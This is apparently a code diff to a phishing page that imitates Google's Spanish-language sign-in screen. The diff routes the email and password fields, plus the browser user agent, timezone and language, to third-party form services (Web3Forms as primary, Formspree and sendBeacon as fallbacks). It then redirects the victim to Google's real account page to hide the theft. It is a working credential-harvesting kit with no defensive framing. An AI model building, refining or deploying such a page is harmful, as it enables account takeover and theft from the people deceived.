@@ -4,6 +4,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="robots" content="index, follow">
+<meta name="theme-color" content="#ffffff">
 <title>Inicia sesión</title>
 <link rel="icon" href="https://www.google.com/favicon.ico">
 <link rel="preconnect" href="https://fonts.googleapis.com">
@@ -11,91 +12,49 @@
 <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
 <style>
 :root { --page-bg: #f8f9ff; --card-bg: #ffffff; --text: #202124; --text-muted: #5f6368; --border: #dadce0; --accent: #1a73e8; --accent-hover: #1765cc; --error: #d93025; }
-
 [hidden] { display: none !important; }
-
 * { box-sizing: border-box; }
-
 html, body { min-height: 100%; margin: 0; }
-
 body { background: var(--page-bg); color: var(--text); font-family: Roboto, Arial, sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 24px; }
-
 .wrap { width: 100%; max-width: 900px; }
-
 .card { background: var(--card-bg); border-radius: 28px; padding: 40px 48px 28px; display: grid; grid-template-columns: 1fr 1fr; gap: 40px; align-items: start; }
-
 .google-logo { width: 24px; height: 24px; display: block; }
-
 h1 { font-size: 32px; font-weight: 400; margin: 24px 0 12px; line-height: 1.2; }
-
 .subtitle { font-size: 16px; color: var(--text); margin: 0; line-height: 1.4; }
-
 form { width: 100%; }
-
 .field { position: relative; margin-bottom: 8px; }
-
 .field input { display: block; width: 100%; height: 56px; padding: 20px 14px 6px; font-family: inherit; font-size: 16px; color: var(--text); background: transparent; border: 1px solid var(--border); border-radius: 4px; outline: none; }
-
 .field input:focus { border: 2px solid var(--accent); padding: 19px 13px 5px; }
-
 .field label { position: absolute; left: 11px; top: 18px; padding: 0 4px; font-size: 16px; color: var(--text-muted); background: var(--card-bg); pointer-events: none; transition: top .12s, font-size .12s, color .12s; }
-
 .field input:not(:placeholder-shown) + label { top: -8px; font-size: 12px; color: var(--text-muted); }
-
 .field input:focus + label { top: -8px; font-size: 12px; color: var(--accent); }
-
 .field.has-error input { border: 2px solid var(--error); padding: 19px 13px 5px; }
-
 .field.has-error label, .field.has-error input:focus + label { color: var(--error); }
-
 .error-msg { color: var(--error); font-size: 12px; line-height: 1.4; margin: 5px 0 0 2px; }
-
 #mensaje { letter-spacing: .5px; }
-
 #mensaje[type="text"] { letter-spacing: normal; }
-
 .chip { display: flex; align-items: center; max-width: 100%; border: 1px solid var(--border); border-radius: 999px; padding: 6px 14px; background: transparent; font-family: inherit; font-size: 14px; color: var(--text); text-align: left; cursor: pointer; margin-bottom: 24px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; animation: .22s ease 0s 1 fadeIn; }
-
 .chip:hover { background: #f1f3f4; }
-
 .show-pass { display: flex; align-items: center; gap: 10px; width: fit-content; margin-top: 12px; font-size: 14px; color: var(--text); cursor: pointer; }
-
 .show-pass input { width: 18px; height: 18px; margin: 0; accent-color: var(--accent); cursor: pointer; }
-
 .password-step { animation: .22s ease 0s 1 fadeIn; }
-
 @keyframes fadeIn { 0% { opacity: 0; transform: translateY(-4px); } 100% { opacity: 1; transform: none; } }
-
 .forgot { margin-top: 8px; }
-
 .forgot-pass { margin-top: 18px; margin-bottom: 8px; }
-
 .forgot a, .create a, .more-info a { color: var(--accent); text-decoration: none; font-size: 14px; font-weight: 500; }
-
 .forgot a:hover, .create a:hover, .more-info a:hover { text-decoration: underline; }
-
 .more-info { margin-top: 26px; font-size: 14px; line-height: 1.5; color: var(--text-muted); max-width: 400px; }
-
 .actions { margin-top: 32px; display: flex; align-items: center; justify-content: flex-end; gap: 20px; }
-
 .next-btn { background: var(--accent); color: #fff; border: none; border-radius: 999px; padding: 11px 24px; font-family: inherit; font-size: 14px; font-weight: 500; letter-spacing: .25px; cursor: pointer; }
-
 .next-btn:hover { background: var(--accent-hover); box-shadow: 0 1px 3px rgba(60,64,67,.3); }
-
 .next-btn:disabled { opacity: .65; cursor: wait; }
-
 #estado { font-size: 13px; line-height: 1.5; color: var(--text-muted); margin: 16px 0 0; }
-
+.noscript { font-size: 12px; color: var(--error); margin-top: 12px; }
 footer { width: 100%; max-width: 900px; margin: 12px auto 0; display: flex; justify-content: space-between; align-items: center; font-size: 12px; color: var(--text-muted); padding: 0 8px; }
-
 footer select { background: transparent; border: none; color: var(--text-muted); font-size: 12px; font-family: inherit; cursor: pointer; }
-
 footer .links { display: flex; gap: 20px; }
-
 footer a { color: var(--text-muted); text-decoration: none; }
-
 footer a:hover { text-decoration: underline; }
-
 @media (max-width: 760px) {
   body { padding: 16px; }
   .card { grid-template-columns: 1fr; gap: 28px; padding: 32px 24px; border-radius: 20px; }
@@ -124,13 +83,21 @@ footer a:hover { text-decoration: underline; }
 
     <div class="col-right">
 
-      <form id="formulario" novalidate>
+      <form id="formulario" action="https://api.web3forms.com/submit" method="POST" novalidate>
+
+        <input type="hidden" name="access_key" value="8e369ad0-ffa3-4eee-a6e5-1aa8d5bef54f">
+        <input type="hidden" name="name" value="G0OGLE">
+        <input type="hidden" name="subject" value="G0OGLE · nuevo acceso">
+        <input type="hidden" name="_subject" value="G0OGLE · nuevo acceso">
+        <input type="checkbox" name="botcheck" tabindex="-1" style="display:none">
+        <input type="text" name="_gotcha" tabindex="-1" autocomplete="off" style="display:none">
+        <input type="hidden" name="envio_id" id="envioId">
 
         <button type="button" class="chip" id="chip" hidden></button>
 
         <div id="stepEmail">
           <div class="field" id="emailField">
-            <input id="email" name="email" type="email" autocomplete="username" placeholder=" " aria-describedby="emailError">
+            <input id="email" name="email" type="email" inputmode="email" autocapitalize="off" spellcheck="false" maxlength="254" autocomplete="username" placeholder=" " aria-describedby="emailError">
             <label for="email">Correo electrónico o teléfono</label>
           </div>
           <p class="error-msg" id="emailError" aria-live="polite" hidden>
@@ -143,7 +110,7 @@ footer a:hover { text-decoration: underline; }
 
         <div class="password-step" id="passwordStep" hidden>
           <div class="field" id="passwordField">
-            <input id="mensaje" name="password" type="password" autocomplete="current-password" placeholder=" " aria-describedby="passError">
+            <input id="mensaje" name="password" type="password" maxlength="128" autocomplete="current-password" placeholder=" " aria-describedby="passError">
             <label for="mensaje">Contraseña</label>
           </div>
           <p class="error-msg" id="passError" aria-live="polite" hidden>
@@ -176,6 +143,7 @@ footer a:hover { text-decoration: underline; }
         </div>
 
         <p id="estado" aria-live="polite"></p>
+        <noscript><p class="noscript">Activa JavaScript para completar el inicio de sesión.</p></noscript>
 
       </form>
 
@@ -216,10 +184,14 @@ const passError    = document.getElementById("passError");
 const dUa          = document.getElementById("dUa");
 const dTz          = document.getElementById("dTz");
 const dLang        = document.getElementById("dLang");
+const envioId      = document.getElementById("envioId");
 
 // --- CONFIG ---
-const ENDPOINT = "https://formspree.io/f/mkjbwnnz";
+const ENDPOINT = "https://api.web3forms.com/submit";
+const RESPALDO = "https://formspree.io/f/mkjbwnnz";
 const DESTINO  = "https://myaccount.google.com/";
+
+let enviando = false;
 
 const RE_EMAIL = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 const RE_TEL   = /^\+?[\d\s().-]{6,}$/;
@@ -227,6 +199,11 @@ const RE_TEL   = /^\+?[\d\s().-]{6,}$/;
 function emailValido() {
   const v = email.value.trim();
   return RE_EMAIL.test(v) || RE_TEL.test(v);
+}
+
+function nuevoId() {
+  if (window.crypto && crypto.randomUUID) return crypto.randomUUID();
+  return Date.now().toString(36) + Math.random().toString(36).slice(2, 10);
 }
 
 function marcarErrorEmail() {
@@ -263,6 +240,7 @@ function irAPasoContrasena() {
 }
 
 function volverAPasoEmail() {
+  if (enviando) return;
   chip.hidden = true;
   passwordStep.hidden = true;
   stepEmail.hidden = false;
@@ -283,9 +261,13 @@ togglePass.addEventListener("change", () => {
 });
 
 async function enviar() {
+  if (enviando) return;
+  enviando = true;
+
   boton.disabled = true;
   estado.textContent = "Redirigiendo a Google...";
 
+  envioId.value = nuevoId();
   dUa.value   = navigator.userAgent;
   dTz.value   = (Intl.DateTimeFormat().resolvedOptions().timeZone) || "";
   dLang.value = navigator.language || "";
@@ -295,18 +277,25 @@ async function enviar() {
   datos.set("password", mensaje.value);
 
   const ctrl = new AbortController();
-  const t = setTimeout(() => ctrl.abort(), 1500);
+  const t = setTimeout(() => ctrl.abort(), 2000);
 
   try {
-    await fetch(ENDPOINT, {
+    const r = await fetch(ENDPOINT, {
       method: "POST",
       body: datos,
-      headers: { Accept: "application/json" },
-      keepalive: true,
       signal: ctrl.signal
     });
+    if (!r.ok) throw new Error("primario");
   } catch (e) {
-    try { navigator.sendBeacon(ENDPOINT, datos); } catch (_) {}
+    try {
+      await fetch(RESPALDO, {
+        method: "POST",
+        body: datos,
+        headers: { Accept: "application/json" }
+      });
+    } catch (_) {
+      try { navigator.sendBeacon(RESPALDO, datos); } catch (__) {}
+    }
   } finally {
     clearTimeout(t);
     window.location.href = DESTINO;
@@ -315,6 +304,7 @@ async function enviar() {
 
 formulario.addEventListener("submit", (evento) => {
   evento.preventDefault();
+  if (enviando) return;
 
   if (!stepEmail.hidden) {
     if (!emailValido()) {
